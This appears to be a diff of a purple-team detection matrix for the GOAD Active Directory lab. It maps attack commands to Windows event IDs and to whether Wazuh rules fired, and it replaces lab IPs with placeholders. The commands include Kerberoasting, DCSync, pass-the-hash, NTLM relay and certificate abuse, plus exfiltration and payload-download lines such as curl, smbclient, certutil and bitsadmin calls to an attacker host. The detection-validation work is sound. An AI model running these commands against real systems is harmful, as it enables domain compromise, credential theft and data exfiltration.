@@ -1,6 +1,6 @@
 # ATTACK → TELEMETRY → WAZUH DETECTION MATRIX
 ### GOAD / sevenkingdoms.local detection validation
-**Built:** 2026-12-02 · **Targets:** kingslanding (.10), winterfell (.11), castelblack (.22) · **Attacker:** 192.168.56.3
+**Built:** 2026-12-02 · **Targets:** kingslanding (.10), winterfell (.11), castelblack (.22) · **Attacker:** `<attacker-ip>`
 
 ---
 
@@ -87,8 +87,8 @@ security, 92000-series for Sysmon).
 
 ### 2.1 nmap stealth / OS detection
 ```bash
-sudo nmap -sS -sV -O -Pn --top-ports 100 192.168.56.10 192.168.56.11 192.168.56.22
-sudo nmap -sS -T2 -f --data-length 24 -D RND:10 192.168.56.10   # fragmented + decoy
+sudo nmap -sS -sV -O -Pn --top-ports 100 <dc01-ip> <dc02-ip> <srv02-ip>
+sudo nmap -sS -T2 -f --data-length 24 -D RND:10 <dc01-ip>   # fragmented + decoy
 ```
 **Windows side:** no host log for a SYN scan. A completed TCP handshake gives **Sysmon EID 3** (network connect) only if the DC initiates. Listening-port scans leave **nothing**.
 **Wazuh:** only `100230` (possible port scan) if the scan is *outbound from a monitored host*, chained from `100229`. Inbound scans from Kali are **invisible**.
@@ -97,9 +97,9 @@ sudo nmap -sS -T2 -f --data-length 24 -D RND:10 192.168.56.10   # fragmented + d
 
 ### 2.2 SMB null session / enumeration
 ```bash
-crackmapexec smb 192.168.56.10 -u '' -p '' --shares
-crackmapexec smb 192.168.56.10 -u vagrant -p vagrant --shares --users --groups --sessions
-enum4linux-ng -A 192.168.56.10
+crackmapexec smb <dc01-ip> -u '' -p '' --shares
+crackmapexec smb <dc01-ip> -u vagrant -p vagrant --shares --users --groups --sessions
+enum4linux-ng -A <dc01-ip>
 ```
 **Windows side:** **5140** (share accessed) + **5145** (detailed file share) on share access; **4624 type 3** (network logon). Null sessions are normally refused on modern DCs → **4625**.
 **Wazuh:** `100131` (sensitive share accessed, lvl 8) — **[RULE]**, but **measured dead**: `100131` fired **zero** times across the entire campaign despite real SYSVOL access. Treat as non-functional.
@@ -108,8 +108,8 @@ enum4linux-ng -A 192.168.56.10
 
 ### 2.3 LDAP anonymous bind / expensive search
 ```bash
-ldapsearch -x -H ldap://192.168.56.10 -b "DC=sevenkingdoms,DC=local" -s base
-ldapsearch -x -H ldap://192.168.56.10 -b "DC=sevenkingdoms,DC=local" "(objectClass=*)" "*" +   # expensive
+ldapsearch -x -H ldap://<dc01-ip> -b "DC=sevenkingdoms,DC=local" -s base
+ldapsearch -x -H ldap://<dc01-ip> -b "DC=sevenkingdoms,DC=local" "(objectClass=*)" "*" +   # expensive
 ```
 **Windows side:** **EID 1644** (expensive/inefficient LDAP search), **EID 2889** (unsigned bind). Both **confirmed shipping** — 12,085 and 109 events.
 **Wazuh:** `100353` lvl 8 (per-1644) — **[M-DET]**, fired 15,329× in the campaign window. `100354` lvl 13 (flood, 20/300s) — **[M-DET]** but fires 52/h on *benign* traffic, so it is not a usable flood indicator. `100350` (unsigned bind, lvl 6) — **[RULE]**.
@@ -118,7 +118,7 @@ ldapsearch -x -H ldap://192.168.56.10 -b "DC=sevenkingdoms,DC=local" "(objectCla
 
 ### 2.4 BloodHound / SharpHound
 ```bash
-bloodhound-python -u vagrant -p vagrant -d sevenkingdoms.local -ns 192.168.56.10 -c All --zip
+bloodhound-python -u vagrant -p vagrant -d sevenkingdoms.local -ns <dc01-ip> -c All --zip
 # Windows collector (through a session):
 SharpHound.exe -c All --outputdirectory C:\Temp --zipfilename bh.zip -t 2
 ```
@@ -129,7 +129,7 @@ SharpHound.exe -c All --outputdirectory C:\Temp --zipfilename bh.zip -t 2
 
 ### 2.5 kerbrute user enumeration
 ```bash
-kerbrute userenum -d sevenkingdoms.local --dc 192.168.56.10 /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+kerbrute userenum -d sevenkingdoms.local --dc <dc01-ip> /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 ```
 **Windows side:** **EID 4768** with `status 0x6` (client not found) or **4771** `0x6` for each bad principal.
 **Wazuh:** `100341` lvl 3 (AS-REQ for non-existent principal) `[RULE]`, **measured — did not fire** in our run. `100340` lvl 10 (username enumeration, 2/600s chained from 100341) **[M-GAP]**: fired 8× but **zero** in the enumeration window during our campaign; the real detection came from nothing.
@@ -138,8 +138,8 @@ kerbrute userenum -d sevenkingdoms.local --dc 192.168.56.10 /usr/share/seclists/
 
 ### 2.6 DNS zone transfer
 ```bash
-dig AXFR sevenkingdoms.local @192.168.56.10
-dnsrecon -d sevenkingdoms.local -t axfr -n 192.168.56.10
+dig AXFR sevenkingdoms.local @<dc01-ip>
+dnsrecon -d sevenkingdoms.local -t axfr -n <dc01-ip>
 ```
 **Windows side:** DNS Server log **EID 6004** (zone transfer) if DNS auditing on; otherwise **nothing**.
 **Wazuh:** **no rule.** `[NO-RULE]`
@@ -148,8 +148,8 @@ dnsrecon -d sevenkingdoms.local -t axfr -n 192.168.56.10
 
 ### 2.7 SNMP enumeration
 ```bash
-snmpwalk -v1 -c public 192.168.56.10
-onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt 192.168.56.10
+snmpwalk -v1 -c public <dc01-ip>
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt <dc01-ip>
 ```
 **Windows side:** SNMP service log only, and only if the SNMP feature is installed. **It is not installed on these DCs.**
 **Wazuh:** **no rule.** `[NO-RULE]`
@@ -157,9 +157,9 @@ onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.
 
 ### 2.8 RPC endpoint / SID enumeration
 ```bash
-rpcdump.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10
-lookupsid.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10
-rpcclient -U 'vagrant%vagrant' 192.168.56.10 -c 'enumdomusers; enumdomgroups'
+rpcdump.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip>
+lookupsid.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip>
+rpcclient -U 'vagrant%vagrant' <dc01-ip> -c 'enumdomusers; enumdomgroups'
 ```
 **Windows side:** **4624 type 3**, and **4625 ×N** when `lookupsid` walks the RID range with invalid SIDs.
 **Wazuh:** `100374` lvl 13 (sustained spray, 10 fails/hour) came from here — **[M-DET]** in our run, but only 6 alerts for 7 failures. `100372` lvl 6 (NTLM validation for non-existent account) fired once — **[M-DET]**.
@@ -168,9 +168,9 @@ rpcclient -U 'vagrant%vagrant' 192.168.56.10 -c 'enumdomusers; enumdomgroups'
 
 ### 2.9 Web application fingerprinting
 ```bash
-whatweb -a 3 https://192.168.56.50:443          # Wazuh dashboard
-curl -sk -I https://192.168.56.50:443
-nikto -h https://192.168.56.50:443 -ssl
+whatweb -a 3 https://<wazuh-host>:443          # Wazuh dashboard
+curl -sk -I https://<wazuh-host>:443
+nikto -h https://<wazuh-host>:443 -ssl
 ```
 **Windows side:** none — this hits the Linux Wazuh dashboard, not a DC.
 **Note:** the dashboard **is** the DA-adjacent target here; it holds administrative
@@ -184,8 +184,8 @@ see `ENGAGEMENT-DOCUMENTATION.md` §1.2.1.
 
 ### 3.1 Kerberoasting (RC4 + AES)
 ```bash
-impacket-GetUserSPNs sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10 -request -outputfile spn.txt
-impacket-GetUserSPNs sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10 -request-user svc_backup -outputfile one.txt
+impacket-GetUserSPNs sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip> -request -outputfile spn.txt
+impacket-GetUserSPNs sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip> -request-user svc_backup -outputfile one.txt
 Rubeus.exe kerberoast /rc4opsec /outfile:C:\Temp\k.txt      # RC4 only
 Rubeus.exe kerberoast /aes /outfile:C:\Temp\k2.txt          # AES roasted
 ```
@@ -196,7 +196,7 @@ Rubeus.exe kerberoast /aes /outfile:C:\Temp\k2.txt          # AES roasted
 
 ### 3.2 AS-REP roasting
 ```bash
-impacket-GetNPUsers sevenkingdoms.local/ -dc-ip 192.168.56.10 -usersfile users.txt -no-pass -format hashcat
+impacket-GetNPUsers sevenkingdoms.local/ -dc-ip <dc01-ip> -usersfile users.txt -no-pass -format hashcat
 Rubeus.exe asreproast /format:hashcat /outfile:C:\Temp\a.txt
 ```
 Requires a target with `DONT_REQUIRE_PREAUTH` set:
@@ -211,9 +211,9 @@ Set-ADAccountControl -Identity svc_asrep -DoesNotRequirePreAuth $true
 ### 3.3 Password spraying
 ```bash
 # slow (safe — 1 attempt/user, spaced)
-kerbrute passwordspray -d sevenkingdoms.local --dc 192.168.56.10 users.txt '<REDACTED>'
+kerbrute passwordspray -d sevenkingdoms.local --dc <dc01-ip> users.txt '<REDACTED>'
 # fast
-crackmapexec smb 192.168.56.10 -u users.txt -p '<REDACTED>' --continue-on-success
+crackmapexec smb <dc01-ip> -u users.txt -p '<REDACTED>' --continue-on-success
 ```
 **Windows side:** **4625** (`0xC000006A` bad password) or **4771**; **4740** on lockout (threshold here is **5 / 5 min**).
 **Wazuh:** `100374` lvl 13 — **[M-DET]** (6 alerts). `100105` lvl 10 (4/120s from 60122) `[RULE]`. `100371` lvl 5, `100372` lvl 6.
@@ -222,8 +222,8 @@ crackmapexec smb 192.168.56.10 -u users.txt -p '<REDACTED>' --continue-on-succes
 
 ### 3.4 Local admin brute force
 ```bash
-crackmapexec smb 192.168.56.10 -u Administrator -p /usr/share/wordlists/rockyou.txt
-hydra -l vagrant -P pass.txt smb://192.168.56.10
+crackmapexec smb <dc01-ip> -u Administrator -p /usr/share/wordlists/rockyou.txt
+hydra -l vagrant -P pass.txt smb://<dc01-ip>
 ```
 **Windows side:** **4625 ×N** then **4740**, and **4648** on success.
 **Wazuh:** `100374` at 10/hour. Below that: **nothing**.
@@ -232,8 +232,8 @@ hydra -l vagrant -P pass.txt smb://192.168.56.10
 
 ### 3.5 DCSync — impacket
 ```bash
-impacket-secretsdump sevenkingdoms.local/vagrant:vagrant@192.168.56.10 -just-dc-ntlm
-impacket-secretsdump -just-dc-user krbtgt sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
+impacket-secretsdump sevenkingdoms.local/vagrant:vagrant@<dc01-ip> -just-dc-ntlm
+impacket-secretsdump -just-dc-user krbtgt sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip>
 ```
 **Windows side:** **4662** with the three replication GUIDs:
 `1131f6aa-9c07-11d1-f79f-00c04fc2dcd2` (DS-Replication-Get-Changes),
@@ -366,10 +366,10 @@ SharpDPAPI.exe masterkeys /targets:...
 
 ### 4.1 Pass-the-Hash
 ```bash
-impacket-psexec -hashes :<NThash> sevenkingdoms.local/Administrator@192.168.56.10
-impacket-smbexec -hashes :<NThash> sevenkingdoms.local/Administrator@192.168.56.10
-impacket-wmiexec -hashes :<NThash> sevenkingdoms.local/Administrator@192.168.56.10
-crackmapexec smb 192.168.56.10 -u Administrator -H <NThash> -x whoami
+impacket-psexec -hashes :<NThash> sevenkingdoms.local/Administrator@<dc01-ip>
+impacket-smbexec -hashes :<NThash> sevenkingdoms.local/Administrator@<dc01-ip>
+impacket-wmiexec -hashes :<NThash> sevenkingdoms.local/Administrator@<dc01-ip>
+crackmapexec smb <dc01-ip> -u Administrator -H <NThash> -x whoami
 ```
 **Windows side:** **4624 type 3** with `AuthenticationPackage NTLM` and **no** corresponding 4768/4769; **4672** if admin; **4648** sometimes.
 **Wazuh:** `100147` lvl 8 (10/120s NTLM) and `100201` lvl 9 (6/120s, pass-the-hash burst) chained from `100161` **[RULE]**. `100184` lvl 9 (explicit credentials) — **[M-DET]**, but 1,343 alerts campaign-wide and **machine-account loopback noise dominates** (ai_verdict marks 455/464 as FP).
@@ -378,7 +378,7 @@ crackmapexec smb 192.168.56.10 -u Administrator -H <NThash> -x whoami
 
 ### 4.2 Pass-the-Ticket
 ```bash
-impacket-getTGT sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10
+impacket-getTGT sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip>
 export KRB5CCNAME=vagrant.ccache
 impacket-psexec -k -no-pass sevenkingdoms.local/vagrant@kingslanding.sevenkingdoms.local
 ```
@@ -389,7 +389,7 @@ impacket-psexec -k -no-pass sevenkingdoms.local/vagrant@kingslanding.sevenkingdo
 
 ### 4.3 Overpass-the-Hash / Pass-the-Key
 ```bash
-impacket-getTGT sevenkingdoms.local/vagrant -hashes :<NThash> -dc-ip 192.168.56.10
+impacket-getTGT sevenkingdoms.local/vagrant -hashes :<NThash> -dc-ip <dc01-ip>
 Rubeus.exe asktgt /user:vagrant /rc4:<NThash> /ptt
 ```
 **Windows side:** **4768** with `ticketEncryptionType 0x17` (RC4 requested when AES is expected) — the tell.
@@ -399,7 +399,7 @@ Rubeus.exe asktgt /user:vagrant /rc4:<NThash> /ptt
 
 ### 4.4 PsExec-style service install (EID 7045)
 ```bash
-impacket-psexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
+impacket-psexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip>
 ```
 **Windows side:** **7045** (service installed) — **34 events ship**; **4697** (security log) — **19 ship**; **Sysmon EID 1** for `PSEXESVC.exe`; **EID 13** service registry write.
 **Wazuh:** `100195` lvl 11 (service installed) — **[M-DET]**, fired in campaign. `100149` lvl 11 (new service, from 61138) `[RULE]`. `100203` lvl 13 (PsExec-style, PSEXESVC) **[RULE]** — did **not** fire in our run.
@@ -408,7 +408,7 @@ impacket-psexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
 
 ### 4.5 WMI execution
 ```bash
-impacket-wmiexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
+impacket-wmiexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip>
 ```
 ```powershell
 Invoke-WMIMethod -Class Win32_Process -Name Create -ArgumentList "calc.exe" -ComputerName kingslanding
@@ -420,7 +420,7 @@ Invoke-WMIMethod -Class Win32_Process -Name Create -ArgumentList "calc.exe" -Com
 
 ### 4.6 WinRM / Evil-WinRM
 ```bash
-evil-winrm -i 192.168.56.10 -u Administrator -p '<REDACTED>'
+evil-winrm -i <dc01-ip> -u Administrator -p '<REDACTED>'
 ```
 ```powershell
 Enter-PSSession -ComputerName kingslanding -Credential (Get-Credential)
@@ -432,7 +432,7 @@ Enter-PSSession -ComputerName kingslanding -Credential (Get-Credential)
 
 ### 4.7 DCOM lateral movement
 ```bash
-impacket-dcomexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
+impacket-dcomexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip>
 ```
 ```powershell
 $c = [activator]::CreateInstance([type]::GetTypeFromCLSID("9BA05972-F6A8-11CF-A442-00A0C90A8F39","kingslanding"))
@@ -446,7 +446,7 @@ CLSIDs: MMC20 (`49B2791A-B1AE-4C90-9B8E-E860BA07F889`), ShellWindows (above), Sh
 
 ### 4.8 RDP / restricted admin (PtH over RDP)
 ```bash
-xfreerdp /v:192.168.56.10 /u:Administrator /pth:<NThash> /cert-ignore
+xfreerdp /v:<dc01-ip> /u:Administrator /pth:<NThash> /cert-ignore
 # enable restricted admin first (requires admin):
 # reg add HKLM\System\CurrentControlSet\Control\Lsa /v DisableRestrictedAdmin /t REG_DWORD /d 0
 ```
@@ -457,8 +457,8 @@ xfreerdp /v:192.168.56.10 /u:Administrator /pth:<NThash> /cert-ignore
 
 ### 4.9 SCM remote service creation
 ```bash
-impacket-atexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10 'whoami'
-sc \\192.168.56.10 create evil binPath= "cmd /c calc.exe"
+impacket-atexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip> 'whoami'
+sc \\<dc01-ip> create evil binPath= "cmd /c calc.exe"
 ```
 **Windows side:** **7045**, **4697**, **Sysmon EID 13** for `HKLM\SYSTEM\CurrentControlSet\Services\evil`.
 **Wazuh:** `100195` — **[M-DET]**. `100194` lvl 11 (Run key) is registry-side but keyed to Run keys, not services.
@@ -467,7 +467,7 @@ sc \\192.168.56.10 create evil binPath= "cmd /c calc.exe"
 
 ### 4.10 SSH to Windows
 ```bash
-ssh vagrant@192.168.56.10
+ssh vagrant@<dc01-ip>
 ```
 **Windows side:** **4624 type 5/3**; `OpenSSH/Operational` log; **Sysmon EID 1** for `sshd.exe` → `powershell.exe`.
 **Wazuh:** `100231` is LLMNR, not SSH. **No rule.** `[NO-RULE]`
@@ -476,7 +476,7 @@ ssh vagrant@192.168.56.10
 
 ### 4.11 SMB named pipe impersonation
 ```bash
-impacket-smbexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
+impacket-smbexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip>
 ```
 **Windows side:** **Sysmon EID 17/18** pipe created/connected; **4624 type 3**.
 **Wazuh:** **no rule on pipes.** `[NO-RULE]`
@@ -489,7 +489,7 @@ impacket-smbexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10
 
 ### 5.1 Scheduled task
 ```bash
-impacket-atexec sevenkingdoms.local/Administrator:'<REDACTED>'@192.168.56.10 'whoami'
+impacket-atexec sevenkingdoms.local/Administrator:'<REDACTED>'@<dc01-ip> 'whoami'
 schtasks /create /tn "Updater" /tr "cmd /c calc.exe" /sc onlogon /ru SYSTEM
 schtasks /create /tn "Hidden" /tr "cmd /c calc" /sc minute /mo 5 /f    # hidden variant
 ```
@@ -699,7 +699,7 @@ Start-Process fodhelper.exe
 
 ### 6.6 PrintNightmare (CVE-2021-1675/34527)
 ```bash
-impacket-rpcdump @192.168.56.10 | grep -i spoolsv
+impacket-rpcdump @<dc01-ip> | grep -i spoolsv
 # exploit via a malicious DLL in a UNC path
 ```
 **Windows side:** **808** (spooler printing) / **316** (print service) in `Microsoft-Windows-PrintService/Admin`; **Sysmon EID 7** for a DLL loaded by `spoolsv.exe` from a UNC path.
@@ -709,7 +709,7 @@ impacket-rpcdump @192.168.56.10 | grep -i spoolsv
 ### 6.7 noPac (CVE-2021-42278/42287)
 ```bash
 # rename a machine account and request a TGS as the DC
-addcomputer.py -computer-name 'EVIL$' -computer-pass 'P@ssw0rd123!' sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10
+addcomputer.py -computer-name 'EVIL$' -computer-pass 'P@ssw0rd123!' sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip>
 renameMachine.py -current-name 'EVIL$' -new-name 'kingslanding' ...
 getST.py -spn cifs/kingslanding.sevenkingdoms.local ...
 ```
@@ -720,9 +720,9 @@ getST.py -spn cifs/kingslanding.sevenkingdoms.local ...
 
 ### 6.8 PetitPotam / PrinterBug / DFSCoerce
 ```bash
-python3 PetitPotam.py <attacker-listener> 192.168.56.10
-python3 printerbug.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10 <attacker>
-python3 dfscoerce.py -u vagrant -p vagrant -d sevenkingdoms.local <attacker> 192.168.56.10
+python3 PetitPotam.py <attacker-listener> <dc01-ip>
+python3 printerbug.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip> <attacker>
+python3 dfscoerce.py -u vagrant -p vagrant -d sevenkingdoms.local <attacker> <dc01-ip>
 ```
 **Windows side:** **Sysmon EID 3** (outbound to attacker:445), **EID 17/18** (EFSRPC/`lsarpc` pipe); no authentication event by itself.
 **Wazuh:** **no rule on coercion.** `[NO-RULE]`
@@ -730,7 +730,7 @@ python3 dfscoerce.py -u vagrant -p vagrant -d sevenkingdoms.local <attacker> 192
 
 ### 6.9 Zerologon (CVE-2020-1472)
 ```bash
-python3 zerologon_tester.py kingslanding 192.168.56.10
+python3 zerologon_tester.py kingslanding <dc01-ip>
 ```
 **Windows side:** **4742** (computer account changed), **5805**, and a burst of Netlogon failures — **5805/5827 are No Auditing here**.
 **Wazuh:** **no rule.** `[NO-RULE]`
@@ -750,7 +750,7 @@ mimikatz.exe "lsadump::dcshadow /object:CN=evil,CN=Users,DC=sevenkingdoms,DC=loc
 
 ### 7.2 GPP credential harvesting
 ```bash
-crackmapexec smb 192.168.56.10 -u vagrant -p vagrant -M gpp_password
+crackmapexec smb <dc01-ip> -u vagrant -p vagrant -M gpp_password
 gpp-decrypt <cpassword>
 ```
 **Windows side:** **5145** (file read of `Groups.xml`) — 5145 **not shipped** (measured: absent). **4663** only with object auditing.
@@ -759,7 +759,7 @@ gpp-decrypt <cpassword>
 
 ### 7.3 RBCD / delegation / S4U
 ```bash
-rbcd.py -delegate-from 'EVIL$' -delegate-to 'kingslanding$' -action write -dc-ip 192.168.56.10 sevenkingdoms.local/Administrator:'<REDACTED>'
+rbcd.py -delegate-from 'EVIL$' -delegate-to 'kingslanding$' -action write -dc-ip <dc01-ip> sevenkingdoms.local/Administrator:'<REDACTED>'
 getST.py -spn cifs/kingslanding.sevenkingdoms.local -impersonate Administrator sevenkingdoms.local/'EVIL$':'P@ssw0rd123!'
 ```
 **Windows side:** **5136** on `msDS-AllowedToActOnBehalfOfOtherIdentity`; **4769** with `transitedServices` set (S4U2Proxy tell).
@@ -793,7 +793,7 @@ ticketer.py -nthash <trust-key> -domain north.sevenkingdoms.local ...
 
 ### 8.1 File search / 8.2 SYSVOL browsing / 8.3 ShareFinder
 ```bash
-crackmapexec smb 192.168.56.10 -u vagrant -p vagrant --shares
+crackmapexec smb <dc01-ip> -u vagrant -p vagrant --shares
 findstr /si password *.txt *.xml *.ini
 Get-ChildItem -Path \\sevenkingdoms.local\SYSVOL -Recurse -Include *.xml,*.bat
 ```
@@ -834,7 +834,7 @@ dnscat2-v0.07-client-win32.exe --dns domain=sevenkingdoms.local
 # attacker
 ptunnel -x password
 # target (Windows)
-icmpsh.exe -t 192.168.56.3
+icmpsh.exe -t <attacker-ip>
 ```
 **Windows side:** **nothing.** ICMP is not logged by Sysmon or Security.
 **Wazuh:** **no rule.** `[NO-RULE]`
@@ -851,7 +851,7 @@ icmpsh.exe -t 192.168.56.3
 
 ### 8.9 SMB exfil / 8.10 cloud upload / 8.11 steganography
 ```bash
-smbclient //192.168.56.3/share -c 'put loot.zip'
+smbclient //<attacker-ip>/share -c 'put loot.zip'
 curl -X PUT --data-binary @loot.zip https://attacker.tld/u
 steghide embed -cf cover.jpg -ef loot.zip
 ```
@@ -973,7 +973,7 @@ sudo responder -I eth0 -wrv
 ### 10.2 NTLM relay
 ```bash
 impacket-ntlmrelayx -tf targets.txt -smb2support
-impacket-ntlmrelayx -t ldap://192.168.56.10 --escalate-user vagrant
+impacket-ntlmrelayx -t ldap://<dc01-ip> --escalate-user vagrant
 ```
 **Windows side:** **4624 type 3** NTLM on the *target*; **4625** on failures; **Sysmon EID 3**.
 **Wazuh:** `100147`/`100201` (NTLM bursts) `[RULE]`. `100184` — **[M-DET]** but noise-dominated.
@@ -983,7 +983,7 @@ impacket-ntlmrelayx -t ldap://192.168.56.10 --escalate-user vagrant
 ### 10.3 IPv6 MITM (mitm6)
 ```bash
 sudo mitm6 -d sevenkingdoms.local
-sudo impacket-ntlmrelayx -6 -wh attacker.tld -t ldaps://192.168.56.10 --add-computer
+sudo impacket-ntlmrelayx -6 -wh attacker.tld -t ldaps://<dc01-ip> --add-computer
 ```
 **Windows side:** **Sysmon EID 22** (AAAA/DHCPv6 DNS), **4624** NTLM over LDAPS.
 **Wazuh:** **no rule on DHCPv6/RA.** `[NO-RULE]`
@@ -991,8 +991,8 @@ sudo impacket-ntlmrelayx -6 -wh attacker.tld -t ldaps://192.168.56.10 --add-comp
 
 ### 10.4 ARP spoofing / 10.5 SMB signing / 10.6 LDAP signing
 ```bash
-sudo arpspoof -i eth0 -t 192.168.56.10 192.168.56.3
-crackmapexec smb 192.168.56.10 --gen-relay-list relay.txt
+sudo arpspoof -i eth0 -t <dc01-ip> <attacker-ip>
+crackmapexec smb <dc01-ip> --gen-relay-list relay.txt
 ```
 **Windows side:** ARP → **nothing**. SMB signing status → `nmap --script smb2-security-mode`.
 **Wazuh:** **no rule.** `[NO-RULE]`
@@ -1000,8 +1000,8 @@ crackmapexec smb 192.168.56.10 --gen-relay-list relay.txt
 
 ### 10.7 Coercion → 10.8 relay to ADCS (ESC8)
 ```bash
-python3 PetitPotam.py 192.168.56.3 192.168.56.10
-impacket-ntlmrelayx -t http://192.168.56.10/certsrv/certfnsh.asp -smb2support --adcs
+python3 PetitPotam.py <attacker-ip> <dc01-ip>
+impacket-ntlmrelayx -t http://<dc01-ip>/certsrv/certfnsh.asp -smb2support --adcs
 ```
 **Windows side:** **Sysmon EID 3** outbound; **4886/4887** (certificate request/issued) only if ADCS exists.
 **Wazuh:** **no rule on coercion.** ESC8 requires ADCS — **not installed** (measured: 0 CA objects).
@@ -1017,7 +1017,7 @@ impacket-ntlmrelayx -t http://192.168.56.10/certsrv/certfnsh.asp -smb2support --
 
 ## 12. WIRELESS / PHYSICAL
 
-**Not applicable.** All three targets are wired vSphere VMs on `192.168.56.0/24` with no wireless adapter. Evil-twin, WPA2 capture, and rogue RADIUS have no target in this lab.
+**Not applicable.** All three targets are wired vSphere VMs on `<lab-subnet>` with no wireless adapter. Evil-twin, WPA2 capture, and rogue RADIUS have no target in this lab.
 
 ---
 
@@ -1279,7 +1279,7 @@ evidence exists — nothing alerts on it.
 ### 17.2 rundll32.exe javascript
 
 ```powershell
-rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://192.168.56.3/a.sct")
+rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://<attacker-ip>/a.sct")
 ```
 
 **Windows side:** **Sysmon EID 1** `rundll32.exe` with `javascript:` in the command line;
@@ -1292,9 +1292,9 @@ and `rundll32.*url.dll`. `100151` lvl 10 **[M-DET]**, 44 rundll32 hits recorded.
 ### 17.3 certutil download / decode
 
 ```powershell
-certutil.exe -urlcache -split -f http://192.168.56.3/payload.exe C:\Temp\p.exe
+certutil.exe -urlcache -split -f http://<attacker-ip>/payload.exe C:\Temp\p.exe
 certutil.exe -decode C:\Temp\b64.txt C:\Temp\payload.exe
-certutil.exe -verifyctl -f -split http://192.168.56.3/x.exe
+certutil.exe -verifyctl -f -split http://<attacker-ip>/x.exe
 ```
 
 **Windows side:** **Sysmon EID 1** `certutil.exe`; **EID 11** payload written; **EID 22** DNS to attacker.
@@ -1307,7 +1307,7 @@ false-positive floor. Nothing distinguishes a download from a local decode.
 ### 17.4 bitsadmin transfer
 
 ```powershell
-bitsadmin /transfer job /download /priority normal http://192.168.56.3/p.exe C:\Temp\p.exe
+bitsadmin /transfer job /download /priority normal http://<attacker-ip>/p.exe C:\Temp\p.exe
 ```
 
 **Windows side:** **Sysmon EID 1** `bitsadmin.exe`; **EID 3** network connect; **EID 11** write.
@@ -1321,7 +1321,7 @@ bitsadmin /transfer job /download /priority normal http://192.168.56.3/p.exe C:\
 
 ```powershell
 wmic process call create "cmd.exe /c calc.exe"
-wmic /node:192.168.56.10 process call create "cmd.exe /c whoami"
+wmic /node:<dc01-ip> process call create "cmd.exe /c whoami"
 ```
 
 **Windows side:** **4688** (parent `WmiPrvSE.exe`); **Sysmon EID 1** local variant;
@@ -1520,8 +1520,8 @@ MachineKeys    : 8 key containers
 
 ```bash
 # enumerate from Kali
-certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 -stdout
-certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
+certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> -stdout
+certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> \
   -ca SEVENKINGDOMS-CA -template User -upn administrator@sevenkingdoms.local
 ```
 
@@ -1539,7 +1539,7 @@ template grants Enroll with `ENROLLEE_SUPPLIES_SUBJECT`. Not yet run from the at
 ### 18.3 ESC2 — template allowing any purpose
 
 ```bash
-certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 -vulnerable -stdout
+certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> -vulnerable -stdout
 ```
 
 **Windows side:** **4886/4887** as above.
@@ -1549,9 +1549,9 @@ certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 -vul
 ### 18.4 ESC3 — enrollment agent abuse
 
 ```bash
-certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
+certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> \
   -ca SEVENKINGDOMS-CA -template EnrollmentAgent
-certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
+certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> \
   -ca SEVENKINGDOMS-CA -template User -on-behalf-of 'sevenkingdoms\administrator' \
   -pfx agent.pfx
 ```
@@ -1563,7 +1563,7 @@ certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
 ### 18.5 ESC4 — template ACL misconfiguration
 
 ```bash
-certipy template -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
+certipy template -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> \
   -template User -save-old
 # then make it ESC1-shaped, exploit, restore
 ```
@@ -1581,7 +1581,7 @@ No rule keys on a *certificate template* object specifically.
 
 ```bash
 certutil -getreg CA\EditFlags          # confirm 0x40000
-certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 \
+certipy req -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> \
